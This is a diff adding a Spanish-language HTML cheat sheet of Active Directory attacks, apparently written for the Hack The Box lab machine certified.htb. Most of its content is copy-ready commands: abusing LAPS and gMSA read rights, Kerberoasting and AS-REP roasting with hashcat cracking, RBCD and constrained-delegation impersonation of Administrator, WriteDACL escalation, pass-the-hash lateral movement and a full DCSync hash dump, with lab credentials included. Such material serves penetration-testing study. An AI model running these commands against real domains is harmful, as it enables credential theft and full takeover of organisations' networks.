+    <span class="c-flag">-S</span> <span class="c-val">10.129.231.186</span>
+
+<span class="c-comment"># ── Verificar acceso con las nuevas credenciales ─────────────────────</span>
+<span class="c-cmd">crackmapexec</span> smb <span class="c-val">10.129.231.186</span> <span class="c-flag">-u</span> <span class="c-val">targetUser</span> <span class="c-flag">-p</span> <span class="c-val">'NewPass123!'</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">ReadLAPSPassword</span>
+      <span class="perm-target">— sobre objeto de equipo</span>
+      <span class="perm-badge badge-orange">ALTO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Leer el atributo <code style="color:var(--cyan)">ms-Mcs-AdmPwd</code> del equipo, que contiene la contraseña del administrador local rotativa gestionada por LAPS.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Resultado</span>
+          <span class="info-val" style="color:var(--green)">Contraseña de Administrador local del equipo → acceso como admin local → secretsdump o evil-winrm.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">bloodyAD</span>
+            <span class="tool-tag">laps.py</span>
+            <span class="tool-tag">crackmapexec</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">READ LAPS PASSWORD</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── bloodyAD ──────────────────────────────────────────────────────────</span>
+<span class="c-cmd">bloodyAD</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-p</span> <span class="c-val">'pass'</span> <span class="c-flag">--host</span> <span class="c-val">DC_IP</span> \
+    get object <span class="c-val">MACHINE$</span> <span class="c-flag">--attr ms-Mcs-AdmPwd</span>
+
+<span class="c-comment"># ── CrackMapExec ──────────────────────────────────────────────────────</span>
+<span class="c-cmd">crackmapexec</span> ldap <span class="c-val">DC_IP</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-p</span> <span class="c-val">pass</span> <span class="c-flag">--laps</span> <span class="c-flag">--kdcHost</span> <span class="c-val">DC_IP</span>
+
+<span class="c-comment"># ── laps.py (impacket) ────────────────────────────────────────────────</span>
+<span class="c-cmd">laps.py</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-p</span> <span class="c-val">pass</span> <span class="c-flag">-l</span> <span class="c-val">DC_IP</span> <span class="c-val">certified.htb</span>
+
+<span class="c-comment"># ── Con la pass de LAPS, acceder al equipo como admin ─────────────────</span>
+<span class="c-cmd">evil-winrm</span> <span class="c-flag">-i</span> <span class="c-val">MACHINE_IP</span> <span class="c-flag">-u</span> <span class="c-val">Administrator</span> <span class="c-flag">-p</span> <span class="c-val">'LAPS_PASSWORD'</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-val">./Administrator:LAPS_PASSWORD@MACHINE_IP</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">ReadGMSAPassword</span>
+      <span class="perm-target">— sobre cuenta gMSA</span>
+      <span class="perm-badge badge-orange">ALTO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Las cuentas gMSA (Group Managed Service Accounts) tienen contraseñas gestionadas por el DC. Si tienes permisos de lectura puedes obtener el hash NTLM y usarlo para autenticarte (Pass-the-Hash).</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">gMSADumper.py</span>
+            <span class="tool-tag">bloodyAD</span>
+            <span class="tool-tag">crackmapexec</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">GMSA PASSWORD DUMP</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── gMSADumper ────────────────────────────────────────────────────────</span>
+<span class="c-cmd">python3 gMSADumper.py</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-p</span> <span class="c-val">pass</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-l</span> <span class="c-val">DC_IP</span>
+<span class="c-comment"># Output: svcAccount$:::&lt;NTLM_HASH&gt;</span>
+
+<span class="c-comment"># ── bloodyAD ──────────────────────────────────────────────────────────</span>
+<span class="c-cmd">bloodyAD</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-p</span> <span class="c-val">pass</span> <span class="c-flag">--host</span> <span class="c-val">DC_IP</span> \
+    get object <span class="c-val">'svcAccount$'</span> <span class="c-flag">--attr msDS-ManagedPassword</span>
+
+<span class="c-comment"># ── Usar el hash NTLM (Pass-the-Hash) ─────────────────────────────────</span>
+<span class="c-cmd">evil-winrm</span> <span class="c-flag">-i</span> <span class="c-val">DC_IP</span> <span class="c-flag">-u</span> <span class="c-val">'svcAccount$'</span> <span class="c-flag">-H</span> <span class="c-val">NTLM_HASH</span>
+<span class="c-cmd">crackmapexec</span> smb <span class="c-val">DC_IP</span> <span class="c-flag">-u</span> <span class="c-val">'svcAccount$'</span> <span class="c-flag">-H</span> <span class="c-val">NTLM_HASH</span></pre>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════ KERBEROS -->
+<div class="section" id="kerberos">
+  <div class="section-header">
+    <span class="section-id">SEC-04</span>
+    <span class="section-title" style="color:var(--cyan)">KERBEROS ATTACKS</span>
+    <span class="severity sev-high">HIGH</span>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">Kerberoastable</span>
+      <span class="perm-target">— usuario con SPN configurado</span>
+      <span class="perm-badge badge-orange">ALTO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Cualquier usuario autenticado puede solicitar un TGS para cuentas con SPN. El TGS está cifrado con el hash NTLM del usuario objetivo → se puede crackear offline.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Pasos</span>
+          <div class="steps-list">
+            <div class="step-item"><span class="step-num">01</span><span class="step-text">Enumerar cuentas con SPN con <strong>GetUserSPNs.py</strong></span></div>
+            <div class="step-item"><span class="step-num">02</span><span class="step-text">Solicitar TGS (-request) → obtener hash en formato $krb5tgs$</span></div>
+            <div class="step-item"><span class="step-num">03</span><span class="step-text">Crackear con hashcat (<strong>modo 13100</strong>) con rockyou.txt</span></div>
+          </div>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">GetUserSPNs.py</span>
+            <span class="tool-tag">hashcat</span>
+            <span class="tool-tag">john</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">KERBEROASTING</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── 1. Enumerar y solicitar todos los TGS ─────────────────────────────</span>
+<span class="c-cmd">GetUserSPNs.py</span> <span class="c-flag">-request</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP certified.htb/user:pass</span> \
+    <span class="c-flag">-outputfile</span> <span class="c-val">kerberoast.txt</span>
+
+<span class="c-comment"># ── 2. Crackear hashes ────────────────────────────────────────────────</span>
+<span class="c-cmd">hashcat</span> <span class="c-flag">-m 13100</span> <span class="c-val">kerberoast.txt /usr/share/wordlists/rockyou.txt</span> <span class="c-flag">--force</span>
+<span class="c-comment"># Alternativa con john:</span>
+<span class="c-cmd">john</span> <span class="c-val">kerberoast.txt</span> <span class="c-flag">--wordlist</span><span class="c-val">=/usr/share/wordlists/rockyou.txt</span>
+
+<span class="c-comment"># ── Targeted Kerberoast (si tienes GenericWrite sobre el usuario) ──────</span>
+<span class="c-cmd">targetedKerberoast.py</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">attacker</span> <span class="c-flag">-p</span> <span class="c-val">pass</span> <span class="c-flag">--dc-ip</span> <span class="c-val">DC_IP</span>
+<span class="c-comment"># Añade SPNs temporales a todos los usuarios donde tengas GenericWrite</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">ASREPRoastable</span>
+      <span class="perm-target">— usuario sin pre-autenticación</span>
+      <span class="perm-badge badge-yellow">MEDIO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Si "Do Not Require Kerberos Preauthentication" está activo, el DC devuelve un AS-REP cifrado con el hash del usuario sin verificar identidad → crackeable offline.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Detección en BloodHound</span>
+          <span class="info-val">Nodo amarillo/naranja con el label <strong>"ASREP Roastable"</strong>. En propiedades: <em>Do Not Require Pre-Authentication = TRUE</em></span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">GetNPUsers.py</span>
+            <span class="tool-tag">hashcat -m 18200</span>
+            <span class="tool-tag">john</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">ASREPROASTING</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── Sin credenciales (si tienes lista de usuarios) ────────────────────</span>
+<span class="c-cmd">GetNPUsers.py</span> <span class="c-val">certified.htb/</span> <span class="c-flag">-usersfile</span> <span class="c-val">users.txt</span> <span class="c-flag">-no-pass</span> \
+    <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP</span> <span class="c-flag">-format</span> <span class="c-val">hashcat</span> <span class="c-flag">-outputfile</span> <span class="c-val">asrep.txt</span>
+
+<span class="c-comment"># ── Con credenciales (enumera automáticamente) ────────────────────────</span>
+<span class="c-cmd">GetNPUsers.py</span> <span class="c-flag">-request</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP</span> \
+    <span class="c-val">certified.htb/judith.mader:judith09</span> <span class="c-flag">-format</span> <span class="c-val">hashcat</span>
+
+<span class="c-comment"># ── Crackear ──────────────────────────────────────────────────────────</span>
+<span class="c-cmd">hashcat</span> <span class="c-flag">-m 18200</span> <span class="c-val">asrep.txt /usr/share/wordlists/rockyou.txt</span></pre>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════ DELEGATION -->
+<div class="section" id="delegation">
+  <div class="section-header">
+    <span class="section-id">SEC-05</span>
+    <span class="section-title" style="color:var(--purple)">DELEGATION ATTACKS</span>
+    <span class="severity sev-critical">CRITICAL</span>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">AllowedToAct (RBCD)</span>
+      <span class="perm-target">— Resource-Based Constrained Delegation</span>
+      <span class="perm-badge badge-red">CRÍTICO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Si puedes escribir el atributo <code style="color:var(--cyan)">msDS-AllowedToActOnBehalfOfOtherIdentity</code> de un equipo, puedes hacer que ese equipo delegue autenticación a una cuenta que controles → impersonar cualquier usuario incluyendo Administrator.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Prerrequisito</span>
+          <span class="info-val">Necesitas una cuenta con SPN (o crear una cuenta de máquina con <strong>addcomputer.py</strong>) y GenericWrite/GenericAll sobre el equipo objetivo.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">rbcd.py</span>
+            <span class="tool-tag">addcomputer.py</span>
+            <span class="tool-tag">getST.py</span>
+            <span class="tool-tag">secretsdump.py</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">RBCD ATTACK — PASO A PASO COMPLETO</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── PASO 1: Crear cuenta de máquina controlada ────────────────────────</span>
+<span class="c-cmd">addcomputer.py</span> <span class="c-flag">-computer-name</span> <span class="c-val">'FAKE$'</span> <span class="c-flag">-computer-pass</span> <span class="c-val">'FakePass123!'</span> \
+    <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP certified.htb/attacker:pass</span>
+
+<span class="c-comment"># ── PASO 2: Configurar RBCD en el equipo objetivo ─────────────────────</span>
+<span class="c-cmd">rbcd.py</span> <span class="c-flag">-delegate-from</span> <span class="c-val">'FAKE$'</span> <span class="c-flag">-delegate-to</span> <span class="c-val">'VICTIM_MACHINE$'</span> \
+    <span class="c-flag">-action write certified.htb/attacker:pass</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP</span>
+
+<span class="c-comment"># ── PASO 3: Obtener ticket de servicio impersonando Administrator ──────</span>
+<span class="c-cmd">getST.py</span> <span class="c-flag">-spn</span> <span class="c-val">'cifs/VICTIM_MACHINE.certified.htb'</span> \
+    <span class="c-flag">-impersonate</span> <span class="c-val">Administrator</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP</span> \
+    <span class="c-val">'certified.htb/FAKE$:FakePass123!'</span>
+
+<span class="c-comment"># ── PASO 4: Usar el ticket ────────────────────────────────────────────</span>
+<span class="c-cmd">export</span> <span class="c-val">KRB5CCNAME=Administrator@cifs_VICTIM_MACHINE.ccache</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-flag">-k -no-pass</span> <span class="c-val">VICTIM_MACHINE.certified.htb</span>
+<span class="c-cmd">psexec.py</span> <span class="c-flag">-k -no-pass</span> <span class="c-val">VICTIM_MACHINE.certified.htb</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">AllowedToDelegate (Constrained)</span>
+      <span class="perm-target">— delegación a servicio específico</span>
+      <span class="perm-badge badge-red">CRÍTICO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">La cuenta puede delegar autenticación a un servicio específico. Con S4U2Self + S4U2Proxy puedes obtener un ticket de servicio como cualquier usuario (incluyendo Domain Admins).</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">getST.py</span>
+            <span class="tool-tag">rubeus (Windows)</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">CONSTRAINED DELEGATION</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── Obtener ST impersonando Administrator ─────────────────────────────</span>
+<span class="c-cmd">getST.py</span> <span class="c-flag">-spn</span> <span class="c-val">'cifs/TARGET.certified.htb'</span> \
+    <span class="c-flag">-impersonate</span> <span class="c-val">Administrator</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP</span> \
+    <span class="c-val">'certified.htb/svcAccount:pass'</span>
+
+<span class="c-comment"># ── Con hash NTLM ─────────────────────────────────────────────────────</span>
+<span class="c-cmd">getST.py</span> <span class="c-flag">-spn</span> <span class="c-val">'cifs/TARGET.certified.htb'</span> \
+    <span class="c-flag">-impersonate</span> <span class="c-val">Administrator</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP</span> \
+    <span class="c-flag">-hashes</span> <span class="c-val">':NTLM_HASH'</span> <span class="c-val">'certified.htb/svcAccount'</span>
+
+<span class="c-comment"># ── Usar ticket ───────────────────────────────────────────────────────</span>
+<span class="c-cmd">export</span> <span class="c-val">KRB5CCNAME=Administrator.ccache</span>
+<span class="c-cmd">wmiexec.py</span> <span class="c-flag">-k -no-pass</span> <span class="c-val">TARGET.certified.htb</span></pre>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════ DACL -->
+<div class="section" id="dacl">
+  <div class="section-header">
+    <span class="section-id">SEC-06</span>
+    <span class="section-title" style="color:var(--green)">DACL MANIPULATION</span>
+    <span class="severity sev-high">HIGH</span>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">WriteDACL</span>
+      <span class="perm-target">— sobre cualquier objeto</span>
+      <span class="perm-badge badge-red">CRÍTICO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Puedes modificar la lista de control de acceso del objeto. Úsalo para darte GenericAll o cualquier otro permiso sobre el objeto y luego explotarlo.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Cadena</span>
+          <div class="attack-chain">
+            <span class="chain-step">WriteDACL</span>
+            <span class="chain-arrow">→</span>
+            <span class="chain-step">dacledit.py FullControl</span>
+            <span class="chain-arrow">→</span>
+            <span class="chain-final">GenericAll</span>
+          </div>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">dacledit.py</span>
+            <span class="tool-tag">PowerView</span>
+            <span class="tool-tag">bloodyAD</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">WRITEDACL → GENERICALL</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── Dar FullControl a tu usuario sobre el objeto target ───────────────</span>
+<span class="c-cmd">dacledit.py</span> <span class="c-flag">-action write</span> <span class="c-flag">-rights FullControl</span> \
+    <span class="c-flag">-principal</span> <span class="c-val">'judith.mader'</span> \
+    <span class="c-flag">-target</span> <span class="c-val">'MANAGEMENT'</span> \
+    <span class="c-val">'certified.htb/judith.mader:judith09'</span> <span class="c-flag">-dc-ip</span> <span class="c-val">10.129.231.186</span>
+
+<span class="c-comment"># ── Dar DCSync rights a tu usuario (si WriteDACL sobre dominio) ───────</span>
+<span class="c-cmd">dacledit.py</span> <span class="c-flag">-action write</span> <span class="c-flag">-rights DCSync</span> \
+    <span class="c-flag">-principal</span> <span class="c-val">'judith.mader'</span> \
+    <span class="c-flag">-target-dn</span> <span class="c-val">'DC=certified,DC=htb'</span> \
+    <span class="c-val">'certified.htb/judith.mader:judith09'</span> <span class="c-flag">-dc-ip</span> <span class="c-val">10.129.231.186</span>
+
+<span class="c-comment"># ── Verificar ACEs del objeto ─────────────────────────────────────────</span>
+<span class="c-cmd">dacledit.py</span> <span class="c-flag">-action read</span> <span class="c-flag">-target</span> <span class="c-val">'MANAGEMENT'</span> \
+    <span class="c-val">'certified.htb/judith.mader:judith09'</span> <span class="c-flag">-dc-ip</span> <span class="c-val">10.129.231.186</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">AllExtendedRights</span>
+      <span class="perm-target">— sobre usuario o dominio</span>
+      <span class="perm-badge badge-red">CRÍTICO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Acceso a todos los derechos extendidos del objeto. Sobre usuarios incluye ForceChangePassword y leer atributos confidenciales (LAPS). Sobre el dominio incluye DS-Replication-Get-Changes-All → <strong>DCSync</strong>.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">secretsdump.py</span>
+            <span class="tool-tag">bloodyAD</span>
+            <span class="tool-tag">mimikatz</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">ALLEXTENDEDRIGHTS → DCSYNC</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── DCSync (si AllExtendedRights sobre el dominio) ────────────────────</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-flag">-just-dc</span> <span class="c-val">certified.htb/attacker:pass@DC_IP</span>
+
+<span class="c-comment"># ── Solo hash del Administrator ───────────────────────────────────────</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-flag">-just-dc-user Administrator</span> \
+    <span class="c-val">certified.htb/attacker:pass@DC_IP</span>
+
+<span class="c-comment"># ── Con el hash → Pass the Hash → admin total ─────────────────────────</span>
+<span class="c-cmd">evil-winrm</span> <span class="c-flag">-i</span> <span class="c-val">DC_IP</span> <span class="c-flag">-u</span> <span class="c-val">Administrator</span> <span class="c-flag">-H</span> <span class="c-val">NTLM_HASH</span>
+<span class="c-cmd">psexec.py</span> <span class="c-flag">-hashes</span> <span class="c-val">:NTLM_HASH</span> <span class="c-val">Administrator@DC_IP</span></pre>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════ LATERAL MOVEMENT -->
+<div class="section" id="lateral">
+  <div class="section-header">
+    <span class="section-id">SEC-07</span>
+    <span class="section-title" style="color:var(--yellow)">LATERAL MOVEMENT</span>
+    <span class="severity sev-high">HIGH</span>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">CanPSRemote / CanRDP / AdminTo</span>
+      <span class="perm-target">— sobre equipo</span>
+      <span class="perm-badge badge-orange">ALTO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">Diferencias</span>
+          <div class="steps-list">
+            <div class="step-item"><span class="step-num" style="color:var(--cyan);border-color:rgba(0,229,255,0.4);background:rgba(0,229,255,0.1)">PS</span><span class="step-text"><strong>CanPSRemote</strong> → WinRM (puerto 5985/5986) → <code style="color:var(--cyan)">evil-winrm</code></span></div>
+            <div class="step-item"><span class="step-num" style="color:var(--green);border-color:rgba(0,255,136,0.4);background:rgba(0,255,136,0.1)">RDP</span><span class="step-text"><strong>CanRDP</strong> → Escritorio Remoto (puerto 3389) → <code style="color:var(--cyan)">xfreerdp</code></span></div>
+            <div class="step-item"><span class="step-num" style="color:var(--red);border-color:rgba(255,56,96,0.4);background:rgba(255,56,96,0.1)">ADM</span><span class="step-text"><strong>AdminTo</strong> → Admin local → <code style="color:var(--cyan)">secretsdump / psexec / wmiexec</code></span></div>
+          </div>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">evil-winrm</span>
+            <span class="tool-tag">xfreerdp</span>
+            <span class="tool-tag">psexec.py</span>
+            <span class="tool-tag">wmiexec.py</span>
+            <span class="tool-tag">secretsdump.py</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">LATERAL MOVEMENT COMMANDS</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── CanPSRemote → WinRM ───────────────────────────────────────────────</span>
+<span class="c-cmd">evil-winrm</span> <span class="c-flag">-i</span> <span class="c-val">MACHINE_IP</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-p</span> <span class="c-val">pass</span>
+<span class="c-cmd">evil-winrm</span> <span class="c-flag">-i</span> <span class="c-val">MACHINE_IP</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-H</span> <span class="c-val">NTLM_HASH</span>   <span class="c-comment"># Pass-the-Hash</span>
+
+<span class="c-comment"># ── CanRDP → Escritorio Remoto ────────────────────────────────────────</span>
+<span class="c-cmd">xfreerdp</span> <span class="c-flag">/u:</span><span class="c-val">user</span> <span class="c-flag">/p:</span><span class="c-val">pass</span> <span class="c-flag">/v:</span><span class="c-val">MACHINE_IP</span> <span class="c-flag">/cert:ignore</span>
+<span class="c-cmd">xfreerdp</span> <span class="c-flag">/u:</span><span class="c-val">user</span> <span class="c-flag">/pth:</span><span class="c-val">NTLM_HASH</span> <span class="c-flag">/v:</span><span class="c-val">MACHINE_IP</span> <span class="c-flag">/cert:ignore</span>
+
+<span class="c-comment"># ── AdminTo → Ejecución remota ────────────────────────────────────────</span>
+<span class="c-cmd">psexec.py</span> <span class="c-val">certified.htb/user:pass@MACHINE_IP</span>
+<span class="c-cmd">wmiexec.py</span> <span class="c-val">certified.htb/user:pass@MACHINE_IP</span>
+<span class="c-cmd">smbexec.py</span> <span class="c-val">certified.htb/user:pass@MACHINE_IP</span>
+
+<span class="c-comment"># ── AdminTo → Dump de credenciales ───────────────────────────────────</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-val">certified.htb/user:pass@MACHINE_IP</span>
+<span class="c-cmd">crackmapexec</span> smb <span class="c-val">MACHINE_IP</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-p</span> <span class="c-val">pass</span> <span class="c-flag">--sam</span>   <span class="c-comment"># SAM local</span>
+<span class="c-cmd">crackmapexec</span> smb <span class="c-val">MACHINE_IP</span> <span class="c-flag">-u</span> <span class="c-val">user</span> <span class="c-flag">-p</span> <span class="c-val">pass</span> <span class="c-flag">--lsa</span>   <span class="c-comment"># LSA secrets</span></pre>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════ DOMAIN -->
+<div class="section" id="domain">
+  <div class="section-header">
+    <span class="section-id">SEC-08</span>
+    <span class="section-title" style="color:var(--red)">DOMAIN COMPROMISE</span>
+    <span class="severity sev-critical">CRITICAL</span>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">DCSync</span>
+      <span class="perm-target">— DS-Replication-Get-Changes-All sobre dominio</span>
+      <span class="perm-badge badge-red">GAME OVER</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body open">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Simula ser un Domain Controller y solicita replicación de todos los hashes NTLM del dominio. Es el objetivo final: obtienes el hash de Administrator y de krbtgt (Golden Ticket).</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Quién lo tiene por defecto</span>
+          <span class="info-val">Domain Admins, Enterprise Admins, Domain Controllers. Si lo tiene otra cuenta → indica compromiso previo o mala configuración.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">secretsdump.py</span>
+            <span class="tool-tag">mimikatz</span>
+            <span class="tool-tag">crackmapexec</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">DCSYNC — DUMP COMPLETO DEL DOMINIO</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── Dump completo de todos los hashes ────────────────────────────────</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-flag">-just-dc</span> <span class="c-val">certified.htb/user:pass@DC_IP</span>
+
+<span class="c-comment"># ── Solo usuarios específicos ─────────────────────────────────────────</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-flag">-just-dc-user Administrator</span> <span class="c-val">certified.htb/user:pass@DC_IP</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-flag">-just-dc-user krbtgt</span> <span class="c-val">certified.htb/user:pass@DC_IP</span>
+
+<span class="c-comment"># ── Con hash NTLM (si ya tienes uno) ─────────────────────────────────</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-flag">-just-dc -hashes</span> <span class="c-val">:NTLM_HASH</span> <span class="c-val">certified.htb/user@DC_IP</span>
+
